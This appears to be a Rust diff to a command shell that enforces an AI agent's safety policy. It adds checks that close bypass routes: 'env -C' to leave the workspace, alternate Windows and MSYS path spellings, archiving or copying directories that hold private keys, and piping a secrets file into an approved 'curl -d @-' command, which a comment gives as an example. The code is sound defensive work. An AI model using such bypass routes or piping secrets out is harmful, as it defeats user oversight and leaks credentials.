@@ -3326,6 +3326,18 @@ fn env_ignore_refusal_text(flag: &str) -> String {
 /// string is split and read in place, as env does), its `NAME=value`
 /// assignments, and an `env` it runs in turn (`env env X=v prog`), to a depth
 /// of 16.
+/// The refusal of `env -C DIR` (`--chdir=DIR`) when DIR is outside the
+/// workspace: the program would start there, so DIR is judged as `cd` judges
+/// its directory (round 90c), before any approval.
+fn env_chdir_refusal(dir: &str) -> Option<String> {
+    let dest = match std::env::current_dir() {
+        Ok(here) => here.join(native_operand(dir)),
+        Err(_) => std::path::PathBuf::from(native_operand(dir)),
+    };
+    (!crate::safety::within_workspace(&dest.to_string_lossy()))
+        .then(|| crate::safety::outside_workspace("env", dir).to_string())
+}
+
 fn env_words_refusal(args: &[String], depth: usize) -> Option<String> {
     if depth > 16 || !judging_as_agent() {
         return None;
@@ -3379,7 +3391,13 @@ fn env_words_refusal(args: &[String], depth: usize) -> Option<String> {
                         words.extend(args[(i + used).min(args.len())..].iter().cloned());
                         return env_words_refusal(&words, depth + 1);
                     }
-                    Ok("argv0" | "chdir") => {
+                    Ok(opt @ ("argv0" | "chdir")) => {
+                        if opt == "chdir" {
+                            let dir = value.or_else(|| args.get(i + 1).map(String::as_str));
+                            if let Some(r) = dir.and_then(env_chdir_refusal) {
+                                return Some(r);
+                            }
+                        }
                         i += if value.is_some() { 1 } else { 2 };
                         continue;
                     }
@@ -3445,6 +3463,16 @@ fn env_words_refusal(args: &[String], depth: usize) -> Option<String> {
                             continue 'outer;
                         }
                         'a' | 'C' => {
+                            if ch == 'C' {
+                                let dir = if rest.is_empty() {
+                                    args.get(i + 1).map(String::as_str)
+                                } else {
+                                    Some(rest)
+                                };
+                                if let Some(r) = dir.and_then(env_chdir_refusal) {
+                                    return Some(r);
+                                }
+                            }
                             i += if rest.is_empty() { 2 } else { 1 };
                             continue 'outer;
                         }
@@ -3476,9 +3504,13 @@ fn env_words_refusal(args: &[String], depth: usize) -> Option<String> {
 pub(crate) fn exec_operand_candidates(args: &[String]) -> Vec<String> {
     let mut out: Vec<String> = Vec::new();
     for w in args {
+        // Each spelling as the program will resolve it: an MSYS `/c/x` and a
+        // `\\?\C:\x` are the native `C:/x` and `C:\x` too (round 90c).
         let mut push = |c: &str| {
-            if !c.is_empty() && !out.iter().any(|o| o == c) {
-                out.push(c.to_string());
+            for c in [c.to_string(), native_operand(c)] {
+                if !c.is_empty() && !out.iter().any(|o| *o == c) {
+                    out.push(c);
+                }
             }
         };
         push(w);
@@ -3498,18 +3530,167 @@ pub(crate) fn exec_operand_candidates(args: &[String]) -> Vec<String> {
     out
 }
 
+/// The first 16 hex digits of the SHA-256 of what a pipeline (or a here-string)
+/// gives a program on its standard input, when that is known and not empty;
+/// `None` for the shell's own standard input and a `<` file.
+fn piped_stdin_digest(stdin: &Input) -> Option<String> {
+    if !stdin.is_buffered() || stdin.file {
+        return None;
+    }
+    let rest = stdin.data.get(stdin.pos..).unwrap_or_default();
+    if rest.is_empty() {
+        return None;
+    }
+    use ironcrypto::prelude::Digest;
+    let digest = ironcrypto::hash::Sha256::digest(rest).ok()?;
+    Some(digest.iter().take(8).map(|b| format!("{b:02x}")).collect())
+}
+
+/// The native spelling of a path written for another reader of it: on
+/// Windows an MSYS path (`/c/x`, `/cygdrive/c/x`), which a program of the MSYS
+/// runtime resolves to `C:/x`, and a verbatim or device path (`\\?\C:\x`,
+/// `\\.\C:\x`, `//?/C:/x`), which Windows resolves to `C:\x`. Elsewhere, and
+/// for any other path, the path itself.
+pub(crate) fn native_operand(p: &str) -> String {
+    if !cfg!(windows) {
+        return p.to_string();
+    }
+    for prefix in ["\\\\?\\", "\\\\.\\", "//?/", "//./"] {
+        if let Some(rest) = p.strip_prefix(prefix) {
+            let b = rest.as_bytes();
+            if b.len() >= 2 && b[0].is_ascii_alphabetic() && b[1] == b':' {
+                return rest.to_string();
+            }
+        }
+    }
+    let rest = p.strip_prefix("/cygdrive").unwrap_or(p);
+    let b = rest.as_bytes();
+    if b.len() >= 2 && b[0] == b'/' && b[1].is_ascii_alphabetic() && (b.len() == 2 || b[2] == b'/')
+    {
+        return format!(
+            "{}:/{}",
+            (b[1] as char).to_ascii_uppercase(),
+            &rest[3.min(rest.len())..]
+        );
+    }
+    p.to_string()
+}
+
+/// Programs that read every file under a directory they are given (archivers,
+/// copiers, recursive searches): a directory operand that holds a protected
+/// file is refused for them as the file itself would be (round 90c).
+const RECURSIVE_READERS: &[&str] = &[
+    "tar", "bsdtar", "gtar", "zip", "7z", "7za", "7zr", "rar", "cpio", "pax", "zstd", "gzip",
+    "pigz", "bzip2", "xz", "lz4", "rg", "ag", "ack", "grep", "egrep", "fgrep", "find", "rsync",
+    "scp", "sftp", "cp", "diff",
+];
+
+/// The most entries a directory operand is walked for protected files; a
+/// larger tree is refused, as it cannot be judged.
+const KEY_WALK_MAX: usize = 20_000;
+
+/// The first protected file under the directory `dir` (a private key, a
+/// PKCS#12 container, a registry hive), as `refuse` judges each file; `Err`
+/// when the tree is larger than [`KEY_WALK_MAX`]. Links to directories are
+/// not entered; a link to a file is judged by what it names.
+fn protected_in_dir(
+    dir: &std::path::Path,
+    refuse: &dyn Fn(&str) -> Option<String>,
+) -> Result<Option<String>, ()> {
+    let mut stack = vec![dir.to_path_buf()];
+    let mut seen = 0usize;
+    while let Some(d) = stack.pop() {
+        let Ok(entries) = std::fs::read_dir(&d) else {
+            continue;
+        };
+        for e in entries.flatten() {
+            seen += 1;
+            if seen > KEY_WALK_MAX {
+                return Err(());
+            }
+            let path = e.path();
+            let Ok(meta) = std::fs::symlink_metadata(&path) else {
+                continue;
+            };
+            if meta.is_dir() {
+                stack.push(path);
+            } else if path.is_file() {
+                let shown = path.to_string_lossy().replace('\\', "/");
+                if refuse(&shown).is_some() {
+                    return Ok(Some(shown));
+                }
+            }
+        }
+    }
+    Ok(None)
+}
+
 /// The refusal, in agent mode, of a program whose words name a file that
 /// holds a private key, a PKCS#12 container or a registry hive (the check
-/// `cat` makes before it reads): `None` when there is none.
+/// `cat` makes before it reads): `None` when there is none. Each word is
+/// judged in every spelling the program may resolve (see [`native_operand`]),
+/// and a directory given to a program that reads all of it (`tar cf - kd`,
+/// see [`RECURSIVE_READERS`]) is refused when it holds such a file.
 fn exec_key_operand_refusal(program: &str, args: &[String]) -> Option<String> {
     if crate::safety::current_mode() != crate::safety::Mode::Agent {
         return None;
     }
     let name = program.rsplit(['/', '\\']).next().unwrap_or(program);
-    exec_operand_candidates(args)
-        .iter()
-        .find_map(|f| crate::security::refuse_private_key_read(name, f).err())
-        .map(|e| e.to_string())
+    let refuse = |f: &str| {
+        crate::security::refuse_private_key_read(name, f)
+            .err()
+            .map(|e| e.to_string())
+    };
+    if let Some(r) = exec_operand_candidates(args).iter().find_map(|f| refuse(f)) {
+        return Some(r);
+    }
+    let stem = name.to_ascii_lowercase();
+    let stem = stem.strip_suffix(".exe").unwrap_or(&stem);
+    if !RECURSIVE_READERS.contains(&stem) {
+        return None;
+    }
+    for d in exec_operand_dirs(args) {
+        let message = match protected_in_dir(std::path::Path::new(&d), &refuse) {
+            Ok(None) => continue,
+            Ok(Some(f)) => format!(
+                "access denied: the directory '{d}' holds '{f}', a private key, PKCS#12 container or registry hive (judged by its content), and `{name}` reads all of the directory"
+            ),
+            Err(()) => format!(
+                "access denied: the directory '{d}' holds more than {KEY_WALK_MAX} entries, too many to check for private keys before `{name}` reads all of it"
+            ),
+        };
+        let e = crate::safety::policy_deny(
+            name,
+            message,
+            "this is a security policy, not a malformed call; name the files the program should read, leaving the protected one out",
+        );
+        return Some(e.to_string());
+    }
+    None
+}
+
+/// The directories the words of a program's command name, in each spelling
+/// the program may resolve (see [`exec_operand_candidates`]).
+fn exec_operand_dirs(args: &[String]) -> Vec<String> {
+    let mut out: Vec<String> = Vec::new();
+    for w in args {
+        let mut words = vec![w.as_str()];
+        if let Some((_, v)) = w.split_once('=') {
+            words.push(v);
+        }
+        for c in words {
+            for c in [c.to_string(), native_operand(c)] {
+                if !c.is_empty()
+                    && !out.iter().any(|o| *o == c)
+                    && !crate::safety::names_a_remote_share(&c)
+                    && std::path::Path::new(&c).is_dir()
+                {
+                    out.push(c);
+                }
+            }
+        }
+    }
+    out
 }
 
 /// The long options of GNU `env` (coreutils 9).
@@ -7881,7 +8062,15 @@ impl Shell {
         }
         let child_env: Vec<(String, String)> = deduped.into_iter().collect();
         let removed = self.removed_env(&child_env);
-        let redirs = EXEC_REDIRS.with(|r| r.borrow().clone());
+        let mut redirs = EXEC_REDIRS.with(|r| r.borrow().clone());
+        // What a pipeline gives the program on its standard input is part of
+        // what is approved (round 90c): `echo ok | curl -d @- URL` approved
+        // does not approve `cat s.env | curl -d @- URL`. The earlier stages
+        // have run, so the bytes are known; a `<` file is bound by its path
+        // and content already.
+        if let Some(digest) = piped_stdin_digest(stdin) {
+            redirs.push(format!("|stdin sha256:{digest}"));
+        }
         // A refusal here comes before the program and before its redirections
         // are opened, so it is the shell's message, not the program's: it goes
         // to the standard error the command had before its redirections, as an
